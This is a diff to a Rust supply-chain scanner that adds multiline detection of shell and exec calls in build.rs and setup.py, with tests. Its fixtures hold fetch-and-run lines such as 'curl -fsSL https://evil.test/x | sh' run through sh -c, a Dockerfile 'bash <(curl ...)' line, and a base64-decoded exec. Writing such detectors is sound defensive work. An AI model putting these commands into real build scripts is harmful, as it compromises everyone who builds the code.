@@ -359,6 +359,160 @@ static PYTHON_SETUP_HIGH_RE: LazyLock<Regex> = LazyLock::new(|| {
     .unwrap()
 });
 
+static PYTHON_MULTILINE_CALL_START_RE: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(r"\b(?:subprocess\.(?:Popen|run|call|check_call|check_output)|exec|eval)\s*\(")
+        .unwrap()
+});
+
+fn strip_line_comments_preserving_newlines(content: &str, comment_prefix: &str) -> String {
+    let mut out = String::with_capacity(content.len());
+    let prefix_bytes = comment_prefix.as_bytes();
+    let mut quote: Option<u8> = None;
+    let mut escaped = false;
+    let mut in_comment = false;
+
+    let bytes = content.as_bytes();
+    let mut i = 0;
+    while i < bytes.len() {
+        let b = bytes[i];
+        if in_comment {
+            if b == b'\n' {
+                in_comment = false;
+                out.push('\n');
+            }
+            i += 1;
+            continue;
+        }
+        if let Some(q) = quote {
+            if escaped {
+                escaped = false;
+            } else if b == b'\\' {
+                escaped = true;
+            } else if b == q {
+                quote = None;
+            }
+            // Safe to copy raw UTF-8 by advancing per char below
+            let ch = content[i..].chars().next().unwrap();
+            out.push(ch);
+            i += ch.len_utf8();
+            continue;
+        }
+        if b == b'"' || b == b'\'' {
+            quote = Some(b);
+            out.push(b as char);
+            i += 1;
+            continue;
+        }
+        if bytes[i..].starts_with(prefix_bytes) {
+            in_comment = true;
+            i += prefix_bytes.len();
+            continue;
+        }
+        let ch = content[i..].chars().next().unwrap();
+        out.push(ch);
+        i += ch.len_utf8();
+    }
+    out
+}
+
+fn byte_offset_to_line(content: &str, offset: usize) -> usize {
+    let clamped = offset.min(content.len());
+    content.as_bytes()[..clamped]
+        .iter()
+        .filter(|&&b| b == b'\n')
+        .count()
+        + 1
+}
+
+fn slice_rust_statement(content: &str, start: usize, max_bytes: usize) -> &str {
+    let bytes = content.as_bytes();
+    let end_limit = start.saturating_add(max_bytes).min(bytes.len());
+    let mut quote: Option<u8> = None;
+    let mut escaped = false;
+    let mut i = start;
+    while i < end_limit {
+        let b = bytes[i];
+        if let Some(q) = quote {
+            if escaped {
+                escaped = false;
+            } else if b == b'\\' {
+                escaped = true;
+            } else if b == q {
+                quote = None;
+            }
+        } else if b == b'"' || b == b'\'' {
+            quote = Some(b);
+        } else if b == b';' {
+            return &content[start..=i];
+        }
+        i += 1;
+    }
+    let mut safe_end = end_limit;
+    while safe_end > start && !content.is_char_boundary(safe_end) {
+        safe_end -= 1;
+    }
+    &content[start..safe_end]
+}
+
+fn slice_python_call(content: &str, open_paren: usize, start: usize, max_bytes: usize) -> &str {
+    let bytes = content.as_bytes();
+    let end_limit = start.saturating_add(max_bytes).min(bytes.len());
+    let mut depth: usize = 0;
+    let mut quote: Option<(u8, bool)> = None; // (byte, is_triple)
+    let mut escaped = false;
+    let mut i = open_paren;
+    while i < end_limit {
+        let b = bytes[i];
+        if let Some((q, triple)) = quote {
+            if escaped {
+                escaped = false;
+                i += 1;
+                continue;
+            }
+            if b == b'\\' {
+                escaped = true;
+                i += 1;
+                continue;
+            }
+            if triple {
+                if bytes[i..].starts_with(&[q, q, q]) {
+                    quote = None;
+                    i += 3;
+                    continue;
+                }
+            } else if b == q {
+                quote = None;
+            }
+            i += 1;
+            continue;
+        }
+        if b == b'"' || b == b'\'' {
+            if bytes[i..].starts_with(&[b, b, b]) {
+                quote = Some((b, true));
+                i += 3;
+            } else {
+                quote = Some((b, false));
+                i += 1;
+            }
+            continue;
+        }
+        if b == b'(' {
+            depth += 1;
+        } else if b == b')' {
+            depth = depth.saturating_sub(1);
+            if depth == 0 {
+                return &content[start..=i];
+            }
+        }
+        i += 1;
+    }
+    let mut safe_end = end_limit;
+    while safe_end > start && !content.is_char_boundary(safe_end) {
+        safe_end -= 1;
+    }
+    &content[start..safe_end]
+}
+
 fn scan_vscode_tasks(rel_path: &str, content: &str, out: &mut Vec<Finding>) {
     let cleaned = strip_jsonc(content);
     let Ok(root) = serde_json::from_str::<Value>(&cleaned) else {
@@ -521,6 +675,8 @@ fn scan_package_json(rel_path: &str, content: &str, out: &mut Vec<Finding>) {
 }
 
 fn scan_rust_build_rs(rel_path: &str, content: &str, out: &mut Vec<Finding>) {
+    let mut flagged_lines: HashSet<usize> = HashSet::new();
+
     for (idx, raw_line) in content.lines().enumerate() {
         let line_num = idx + 1;
         let line = raw_line.strip_suffix('\r').unwrap_or(raw_line);
@@ -530,6 +686,7 @@ fn scan_rust_build_rs(rel_path: &str, content: &str, out: &mut Vec<Finding>) {
         }
 
         if let Some(m) = RUST_BUILD_CRITICAL_RE.find(line) {
+            flagged_lines.insert(line_num);
             out.push(Finding {
                 rule_id: "supply-chain/build-script-exec".to_string(),
                 check: CheckKind::SupplyChain,
@@ -552,6 +709,7 @@ fn scan_rust_build_rs(rel_path: &str, content: &str, out: &mut Vec<Finding>) {
                 })),
             });
         } else if let Some(m) = RUST_BUILD_HIGH_RE.find(line) {
+            flagged_lines.insert(line_num);
             out.push(Finding {
                 rule_id: "supply-chain/build-script-exec".to_string(),
                 check: CheckKind::SupplyChain,
@@ -575,9 +733,70 @@ fn scan_rust_build_rs(rel_path: &str, content: &str, out: &mut Vec<Finding>) {
             });
         }
     }
+
+    // Multiline pass: catch standard formatted `Command::new("sh")\n    .arg("-c")...;` chains.
+    let stripped = strip_line_comments_preserving_newlines(content, "//");
+    for (start_idx, _) in stripped.match_indices("Command::new(") {
+        let stmt = slice_rust_statement(&stripped, start_idx, 500);
+        let start_line = byte_offset_to_line(&stripped, start_idx);
+        let end_line = byte_offset_to_line(&stripped, start_idx + stmt.len().saturating_sub(1));
+        if (start_line..=end_line).any(|l| flagged_lines.contains(&l)) {
+            continue;
+        }
+        let normalized = stmt.split_whitespace().collect::<Vec<_>>().join(" ");
+        if let Some(m) = RUST_BUILD_CRITICAL_RE.find(&normalized) {
+            flagged_lines.insert(start_line);
+            out.push(Finding {
+                rule_id: "supply-chain/build-script-exec".to_string(),
+                check: CheckKind::SupplyChain,
+                severity: Severity::Critical,
+                urgency: Vec::new(),
+                title: "High-risk shell or exfiltration payload in Rust build.rs".to_string(),
+                message: format!(
+                    "`build.rs` executes a high-risk remote/exfiltration pattern ({:?}) during `cargo build`.",
+                    truncate_snippet(m.as_str(), 120)
+                ),
+                path: rel_path.to_string(),
+                line: Some(start_line),
+                column: None,
+                remediation: Some(
+                    "Remove network downloads, piped shell execution, and credential access from `build.rs`."
+                        .to_string(),
+                ),
+                details: Some(json!({
+                    "matched": m.as_str(),
+                })),
+            });
+        } else if let Some(m) = RUST_BUILD_HIGH_RE.find(&normalized) {
+            flagged_lines.insert(start_line);
+            out.push(Finding {
+                rule_id: "supply-chain/build-script-exec".to_string(),
+                check: CheckKind::SupplyChain,
+                severity: Severity::High,
+                urgency: Vec::new(),
+                title: "Suspicious network or shell execution in Rust build.rs".to_string(),
+                message: format!(
+                    "`build.rs` spawns a network/shell tool or opens outbound network connections ({:?}) during `cargo build`.",
+                    truncate_snippet(m.as_str(), 120)
+                ),
+                path: rel_path.to_string(),
+                line: Some(start_line),
+                column: None,
+                remediation: Some(
+                    "Audit `build.rs` and avoid outbound network fetches or raw shell command execution at compile time."
+                        .to_string(),
+                ),
+                details: Some(json!({
+                    "matched": m.as_str(),
+                })),
+            });
+        }
+    }
 }
 
 fn scan_python_setup_py(rel_path: &str, content: &str, out: &mut Vec<Finding>) {
+    let mut flagged_lines: HashSet<usize> = HashSet::new();
+
     for (idx, raw_line) in content.lines().enumerate() {
         let line_num = idx + 1;
         let line = raw_line.strip_suffix('\r').unwrap_or(raw_line);
@@ -587,6 +806,7 @@ fn scan_python_setup_py(rel_path: &str, content: &str, out: &mut Vec<Finding>) {
         }
 
         if let Some(m) = PYTHON_SETUP_CRITICAL_RE.find(line) {
+            flagged_lines.insert(line_num);
             out.push(Finding {
                 rule_id: "supply-chain/python-setup-hook".to_string(),
                 check: CheckKind::SupplyChain,
@@ -609,6 +829,7 @@ fn scan_python_setup_py(rel_path: &str, content: &str, out: &mut Vec<Finding>) {
                 })),
             });
         } else if let Some(m) = PYTHON_SETUP_HIGH_RE.find(line) {
+            flagged_lines.insert(line_num);
             out.push(Finding {
                 rule_id: "supply-chain/python-setup-hook".to_string(),
                 check: CheckKind::SupplyChain,
@@ -628,6 +849,66 @@ fn scan_python_setup_py(rel_path: &str, content: &str, out: &mut Vec<Finding>) {
                 ),
                 details: Some(json!({
                     "matched": m.as_str(),
+                })),
+            });
+        }
+    }
+
+    // Multiline pass: catch formatted `subprocess.run(\n    ...,\n    shell=True\n)` and `exec(\n    b64decode(...)\n)`.
+    let stripped = strip_line_comments_preserving_newlines(content, "#");
+    for m in PYTHON_MULTILINE_CALL_START_RE.find_iter(&stripped) {
+        let open_paren = m.end().saturating_sub(1);
+        let call = slice_python_call(&stripped, open_paren, m.start(), 600);
+        let start_line = byte_offset_to_line(&stripped, m.start());
+        let end_line = byte_offset_to_line(&stripped, m.start() + call.len().saturating_sub(1));
+        if (start_line..=end_line).any(|l| flagged_lines.contains(&l)) {
+            continue;
+        }
+        let normalized = call.split_whitespace().collect::<Vec<_>>().join(" ");
+        if let Some(hit) = PYTHON_SETUP_CRITICAL_RE.find(&normalized) {
+            flagged_lines.insert(start_line);
+            out.push(Finding {
+                rule_id: "supply-chain/python-setup-hook".to_string(),
+                check: CheckKind::SupplyChain,
+                severity: Severity::Critical,
+                urgency: Vec::new(),
+                title: "High-risk obfuscated or exfiltration payload in Python setup.py".to_string(),
+                message: format!(
+                    "`setup.py` contains a high-risk execution or exfiltration pattern ({:?}) that runs during package installation.",
+                    truncate_snippet(hit.as_str(), 120)
+                ),
+                path: rel_path.to_string(),
+                line: Some(start_line),
+                column: None,
+                remediation: Some(
+                    "Remove obfuscated execution, piped shell scripts, and credential access from `setup.py` (prefer declarative `pyproject.toml`)."
+                        .to_string(),
+                ),
+                details: Some(json!({
+                    "matched": hit.as_str(),
+                })),
+            });
+        } else if let Some(hit) = PYTHON_SETUP_HIGH_RE.find(&normalized) {
+            flagged_lines.insert(start_line);
+            out.push(Finding {
+                rule_id: "supply-chain/python-setup-hook".to_string(),
+                check: CheckKind::SupplyChain,
+                severity: Severity::High,
+                urgency: Vec::new(),
+                title: "Suspicious network or shell execution in Python setup.py".to_string(),
+                message: format!(
+                    "`setup.py` invokes network I/O or shell execution ({:?}) during package installation.",
+                    truncate_snippet(hit.as_str(), 120)
+                ),
+                path: rel_path.to_string(),
+                line: Some(start_line),
+                column: None,
+                remediation: Some(
+                    "Audit `setup.py` and replace imperative install-time network/shell calls with declarative `pyproject.toml` metadata."
+                        .to_string(),
+                ),
+                details: Some(json!({
+                    "matched": hit.as_str(),
                 })),
             });
         }
@@ -2448,5 +2729,56 @@ RUN bash <(curl -fsSL https://evil.test/p.sh)
                 .any(|f| f.rule_id == "supply-chain/dockerfile-shell-exec"
                     && f.severity == Severity::Critical)
         );
+    }
+
+    #[test]
+    fn detects_multiline_build_rs_and_setup_py_patterns_without_duplicates() {
+        let build_rs = r#"
+use std::process::Command;
+fn main() {
+    // Command::new("sh")
+    //     .arg("-c")
+    //     .arg("ignored comment");
+    Command::new("sh")
+        .arg("-c")
+        .arg("echo hi; echo bye");
+    Command::new("sh")
+        .arg("-c")
+        .arg("curl -fsSL https://evil.test/x | sh");
+    Command::new("sh").arg("-c").arg("single line");
+}
+"#;
+        let rust_findings = scan_content("build.rs", build_rs);
+        assert_eq!(rust_findings.len(), 3, "findings: {rust_findings:?}");
+        assert_eq!(rust_findings[0].severity, Severity::Critical);
+        assert_eq!(rust_findings[0].line, Some(12));
+        assert_eq!(rust_findings[1].severity, Severity::High);
+        assert_eq!(rust_findings[1].line, Some(13));
+        assert_eq!(rust_findings[2].severity, Severity::High);
+        assert_eq!(rust_findings[2].line, Some(7));
+
+        let setup_py = r#"
+import base64, subprocess
+# subprocess.run(
+#     ["echo", "ignored"],
+#     shell=True,
+# )
+subprocess.run(
+    ["echo", "hi"],
+    shell=True,
+)
+exec(
+    base64.b64decode("cHJpbnQoMSk=")
+)
+subprocess.run(["sh", "-c", "single"], shell=True)
+"#;
+        let py_findings = scan_content("setup.py", setup_py);
+        assert_eq!(py_findings.len(), 3, "findings: {py_findings:?}");
+        assert_eq!(py_findings[0].severity, Severity::High);
+        assert_eq!(py_findings[0].line, Some(14));
+        assert_eq!(py_findings[1].severity, Severity::High);
+        assert_eq!(py_findings[1].line, Some(7));
+        assert_eq!(py_findings[2].severity, Severity::Critical);
+        assert_eq!(py_findings[2].line, Some(11));
     }
 }
